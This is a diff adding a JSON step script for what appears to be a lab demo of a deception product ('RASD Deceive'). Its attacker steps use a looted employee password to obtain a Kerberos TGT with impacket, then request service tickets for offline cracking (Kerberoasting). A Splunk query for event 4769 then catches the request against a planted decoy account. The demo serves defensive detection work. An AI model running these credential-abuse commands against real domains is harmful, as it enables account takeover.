@@ -1,0 +1,70 @@
+{
+ "name": "s04-bait",
+ "steps": [
+  {
+   "do": "focus",
+   "win": "kali - attacker console",
+   "where": "body"
+  },
+  {
+   "do": "key",
+   "keys": "ctrl+l"
+  },
+  {
+   "do": "cue",
+   "label": "The quiet way",
+   "text": "The second password is an employee's. The domain answers its people, even from outside.",
+   "side": "atk"
+  },
+  {
+   "do": "run",
+   "session": "kali",
+   "cmd": "cd ~/op && impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2",
+   "win": "kali - attacker console",
+   "hold": 6,
+   "timeout": 900,
+   "speed": 1.0,
+   "must": "Saving ticket"
+  },
+  {
+   "do": "cue",
+   "label": "A ticket for every service",
+   "text": "One roastable ticket per service account, each crackable offline at home.",
+   "side": "atk"
+  },
+  {
+   "do": "run",
+   "session": "kali",
+   "cmd": "export KRB5CCNAME=~/op/n.salem.ccache; for s in MSSQLSvc/sqlrpt01.lab.local:1433 MSSQLSvc/sql01.lab.local:1433 MSSQLSvc/sql02.lab.local:1433 HTTP/intranet.lab.local HTTP/app01.lab.local:8443; do impacket-getST -k -no-pass -spn $s lab.local/n.salem -dc-ip 192.168.56.129 >/dev/null 2>&1 && echo \"  ticket  $s\"; done",
+   "win": "kali - attacker console",
+   "hold": 9,
+   "timeout": 900,
+   "speed": 1.0,
+   "must": "ticket  MSSQLSvc"
+  },
+  {
+   "do": "run",
+   "session": "analyst",
+   "win": "analyst@soc - RASD",
+   "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1558.003-5.at",
+   "cut": true
+  },
+  {
+   "do": "expect",
+   "spl": "index=wineventlog host=LAB-DC01 \"4769\" svc_sqlreport _time>={t0}",
+   "timeout": 120,
+   "least": 1
+  },
+  {
+   "do": "cue",
+   "label": "One of them is not real",
+   "text": "sqlrpt01 was planted by RASD Deceive. No real job ever asks for its ticket.",
+   "side": "def",
+   "status": "ALERT"
+  },
+  {
+   "do": "wait",
+   "s": 9
+  }
+ ]
+}
